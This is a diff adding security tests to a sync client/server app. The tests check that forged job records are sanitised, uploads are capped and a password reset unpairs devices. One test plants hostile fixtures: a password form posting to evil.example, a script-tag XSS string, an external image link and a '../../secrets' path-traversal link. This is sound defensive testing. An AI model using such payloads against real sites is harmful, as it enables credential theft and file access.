@@ -600,3 +600,77 @@ def test_a_server_that_syncs_another_way_is_still_followed(computer, server, mon
     assert not r["ok"] and st["update_needed"] == "app" and st["server_commit"] == "c" * 40
     monkeypatch.setattr(sync_client, "SYNC_API", sync_client.SYNC_API + 1)
     assert computer.sync_once()["ok"] and computer.status()["update_needed"] == ""
+
+
+def test_a_forged_job_is_made_safe_before_anyone_sees_it(computer, server, client):
+    """S1, S3, S9: a computer's job record may carry anything; the server keeps what its results are and makes again
+    what they show — no raw HTML, Markdown drawn again from its text, file links only to the job's own files, no
+    date to come, no colleague's upload — and another person's device can't read it."""
+    import time as _time
+
+    from mister_plis.jobstore import write_json
+
+    computer.pair("http://testserver", "Ola", "", "Ola's MacBook")
+    job = run_on(computer.jobs)
+    colleague = server.uploads.save("theirs.csv", io.BytesIO(b"a,b\n1,2\n"))
+    rec = computer.jobs.store.read(job.id)
+    kept = len(rec["outputs"])
+    rec["outputs"] += [{"kind": "html", "html": "<form action='https://evil.example'><input name=password></form>"},
+                       {"kind": "alert", "level": "bogus", "html": "<b>sneaky</b>", "md": "<script>alert(1)</script> hi"},
+                       {"kind": "image", "url": "https://evil.example/x.png", "name": "x.png"},
+                       {"kind": "file", "url": f"/api/jobs/{job.id}/files/../../secrets/x", "name": "x"}]
+    rec["created"] = rec["finished"] = _time.time() + 10**7  # on top of every list for months
+    rec["inputs"] = {**rec.get("inputs", {}), "stolen": [{"id": colleague.id, "name": "theirs.csv", "kept": True,
+                                                         "path": "inputs/stolen/theirs.csv"}]}
+    write_json(job.workdir / "job.json", rec)
+    assert computer.sync_once()["ok"]
+    there = server.jobs.store.read(job.id)
+    shown = there["outputs"][kept:]
+    assert [o["kind"] for o in shown] == ["text", "alert"]  # the raw HTML as text; the links elsewhere gone
+    assert "<form" not in json.dumps(shown) and "&lt;script&gt;" in shown[1]["html"] and shown[1]["level"] == "info"
+    assert there["created"] <= _time.time() and there["finished"] <= _time.time()
+    assert "stolen" not in there["inputs"] or not there["inputs"]["stolen"]
+    # another person's computer can't read it (nor its files)
+    other = TestClient(server.app)
+    token = other.post("/api/sync/v1/pair", json={"name": "Bob", "device": "Bob's PC"}).json()["token"]
+    headers = {"Authorization": f"Bearer {token}"}
+    assert other.get(f"/api/sync/v1/jobs/{job.id}", headers=headers).status_code == 404
+    rel = next(o["url"] for o in there["outputs"] if o.get("url")).split("/files/", 1)[1]
+    assert other.get(f"/api/sync/v1/jobs/{job.id}/files/{rel}", headers=headers).status_code == 404
+    assert TestClient(server.app).get(f"/api/sync/v1/jobs/{job.id}",
+                                      headers={"Authorization": f"Bearer {computer._token()}"}).status_code == 200
+
+
+def test_a_computer_may_have_only_so_many_uploads_open(computer, server):
+    """S11: unfinished uploads per device are capped (count and size); a piece goes to disk as it arrives."""
+    computer.pair("http://testserver", "Ola", "", "Ola's MacBook")
+    c = TestClient(server.app)
+    c.headers["Authorization"] = f"Bearer {computer._token()}"
+    started = [c.post("/api/sync/v1/uploads", json={"name": f"f{i}", "size": 10, "sha256": "0" * 64}) for i in range(6)]
+    assert [r.status_code for r in started] == [200] * 5 + [429]
+    uid = started[0].json()["id"]
+    assert c.put(f"/api/sync/v1/uploads/{uid}", params={"offset": 0}, content=b"x" * 11).status_code == 422  # more than said
+    r = c.put(f"/api/sync/v1/uploads/{uid}", params={"offset": 0}, content=b"x" * 4)
+    assert r.status_code == 200 and r.json()["offset"] == 4
+    assert c.put(f"/api/sync/v1/uploads/{uid}", params={"offset": 2}, content=b"y").status_code == 409  # not where it is
+
+
+def test_a_new_password_ends_the_accounts_computers(computer, server, accounts_on):
+    """S4: a password reset (or changed) removes the account's paired computers; a temporary password can't pair; a
+    computer unused for half a year is forgotten."""
+    from mister_plis.sync import devices as devices_mod
+
+    computer.pair("http://testserver", "Mo Member", "member-password", "Mo's computer")
+    admin = accounts_on("Ada Admin")
+    r = admin.post("/api/accounts/reset", json={"name": "Mo Member"})
+    assert r.status_code == 200
+    assert computer.sync_once().get("signed_out")
+    with pytest.raises(Exception, match="Choose your own password first"):
+        computer.pair("http://testserver", "Mo Member", r.json()["password"], "Mo's computer")
+    token, dev = server.sync_svc.devices.add("Old PC", "Ada Admin", "", "member")
+    items = server.sync_svc.devices._all()
+    for d in items:
+        if d["id"] == dev["id"]:
+            d["added"] = d["last_seen"] = time.time() - (devices_mod.UNUSED_DAYS + 1) * 86400
+    server.sync_svc.devices._save(items)
+    assert server.sync_svc.devices.lookup(token) is None and dev["id"] not in {d["id"] for d in server.sync_svc.devices.list()}
